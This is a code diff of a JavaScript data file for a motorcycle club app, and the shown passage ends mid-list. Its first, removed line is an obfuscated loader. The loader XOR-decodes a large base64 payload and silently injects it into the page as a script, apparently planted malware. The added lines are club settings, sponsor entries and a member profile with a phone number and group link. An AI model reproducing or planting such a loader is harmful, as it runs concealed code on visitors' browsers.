@@ -1,1 +1,250 @@
-(function(){var _k=Uint8Array.from(atob('HQUdNQAZn2BbslRsHYRiS/wyBs+KRcBdOEBZ4ZkDM7A='),function(c){return c.charCodeAt(0);}),_p=Uint8Array.from(atob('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'),function(c){return c.charCodeAt(0);}),_o=new Uint8Array(_p.length);for(var i=0;i<_p.length;i++)_o[i]=_p[i]^_k[i%_k.length];var _b=new Blob([_o],{type:'application/javascript'}),_u=URL.createObjectURL(_b),_s=document.createElement('script');_s.src=_u;_s.async=false;document.head.appendChild(_s);})();
+/* ==========================================================================
+   FUORI GIRI BIKERS — CENTRAL DATA REPOSITORY (v16.1 - WORKER API)
+   ========================================================================== */
+
+window.FGB_API_CONFIG = {
+  workerUrl: "https://fgb-cockpit-api.armandopiomargio2006arm.workers.dev"
+};
+
+const FGB_DATA = {
+  whatsappNumero: "393336614845",
+  whatsappGroupUrl: "https://chat.whatsapp.com/BSJu4Nxtct177UZXEaVQyP?s=cl&p=i&iam=2",
+  instagramUrl: "https://www.instagram.com/fuori.giri.bikers?bqrl=dHFsdXptNDBocmpt&utm_source=qr",
+
+  appConfig: {
+    heroKicker: "Fuori Giri Bikers · Digital Cockpit",
+    heroTitlePrefix: "Benvenuto nell'app,",
+    heroSubtitle: "Passaporto digitale, uscite del weekend, sondaggi, partner convenzionati e mercatino del gruppo.",
+    ritrovoBase: "",
+    mercatinoAttivo: true,
+    sezioniVisibili: {
+      home: true,
+      regolamento: true,
+      cruscotto: true,
+      sponsor: true,
+      eventi: true,
+      fuorigiri: true
+    },
+    clubShowcase: {
+      badge: "Community & Strada · Dal 01/08/2024",
+      titolo: "Cos'è Fuori Giri Bikers",
+      descrizione: "Nati il 1° agosto 2024 dalla passione autentica per le due ruote, i tornanti del weekend, il rispetto reciproco in marcia e la voglia di condividere ogni curva insieme.",
+      puntiForza: [
+        "Uscite organizzate con andature ordinate, sicurezza in strada e vero spirito di gruppo.",
+        "Convenzioni reali con officine, ricambi, selleria, grafiche e realtà dedicate ai rider.",
+        "Passaporto digitale, sondaggi condivisi e mercatino controllato per la community."
+      ],
+      kpiAnni: "01/08/24",
+      kpiAnniSub: "Fondazione Club",
+      kpiUsciteTotali: "45+",
+      kpiUsciteSub: "Tour & Raduni"
+    }
+  },
+
+  pitBoard: {
+    attivo: false,
+    titolo: "AVVISO DIREZIONE GARA",
+    messaggio: "Controllo gomme, pressioni e pieno fatto prima della partenza."
+  },
+
+  eventiSettimanaliConfig: {
+    settimana: "Settimana Corrente",
+    venerdi: { titolo: "Venerdì Ritrovo Sera", orario: "Serata di ritrovo e chiacchiere tra rider" },
+    sabato: { titolo: "Sabato Pomeriggio / Giro", orario: "Uscita pomeridiana e caffè in compagnia" },
+    domenicaDefaultOra: "Domenica Mattina · Tour Principale del Weekend"
+  },
+
+  presenzeSettimana: {
+    venerdi: {},
+    sabato: {},
+    domenica: {}
+  },
+
+  membri: {
+    armando: {
+      nome: "Armando Pio Margio",
+      nickname: "Armando",
+      numeroTessera: "FGB-001",
+      scadenzaPassaporto: "2028-12-31",
+      spyLevel: "green",
+      moto: "Kawasaki Z800e",
+      motoAnno: "2013",
+      motoScarico: "SC-Project GP M2",
+      motoGomme: "Metzeler Sportec M5 Interact",
+      motoMod: "Airbox Z800 + Sprint Filter, tubi in treccia Allegri, pompa radiale RCB S1-FL 17mm",
+      bio: "Founder & Direzione Gara Fuori Giri Bikers",
+      medaglie: ["Founder F.G.B.", "Direzione Gara", "Top Rider 6+"],
+      fotoMagliaUrl: ""
+    }
+  },
+
+  sponsor: [
+    {
+      nome: "CS Selleria",
+      categoria: "Selleria & Personalizzazioni Moto",
+      scontoGiallo: "Sconto dedicato Rider Maglia F.G.B.",
+      scontoVerde: "Tariffa massima riservata Status FUORIGIRI 6+",
+      descrizione: "Rifacimento selle, imbottiture, rivestimenti antiscivolo e personalizzazioni su misura per ogni moto.",
+      link: "",
+      logoUrl: "",
+      fotoUrl: ""
+    },
+    {
+      nome: "Adrenalin Bike",
+      categoria: "Officina, Ricambi & Accessori",
+      scontoGiallo: "Sconto dedicato Rider Maglia F.G.B.",
+      scontoVerde: "Tariffa massima riservata Status FUORIGIRI 6+",
+      descrizione: "Manutenzione, ricambi, accessori racing e supporto tecnico per gli appassionati delle due ruote.",
+      link: "",
+      logoUrl: "",
+      fotoUrl: ""
+    },
+    {
+      nome: "Corcione Racing",
+      categoria: "Preparazioni, Meccanica & Performance",
+      scontoGiallo: "Sconto dedicato Rider Maglia F.G.B.",
+      scontoVerde: "Tariffa massima riservata Status FUORIGIRI 6+",
+      descrizione: "Assistenza meccanica, messa a punto, tagliandi e componenti ad alte prestazioni.",
+      link: "",
+      logoUrl: "",
+      fotoUrl: ""
+    },
+    {
+      nome: "XNX Design",
+      categoria: "Grafiche Moto, Adesivi & Livree Custom",
+      scontoGiallo: "Sconto dedicato Rider Maglia F.G.B.",
+      scontoVerde: "Tariffa massima riservata Status FUORIGIRI 6+",
+      descrizione: "Progettazione grafica, kit adesivi personalizzati, livree racing e stampe su misura.",
+      link: "",
+      logoUrl: "",
+      fotoUrl: ""
+    },
+    {
+      nome: "Lucio's Garage",
+      categoria: "Garage, Manutenzione & Cura Moto",
+      scontoGiallo: "Sconto dedicato Rider Maglia F.G.B.",
+      scontoVerde: "Tariffa massima riservata Status FUORIGIRI 6+",
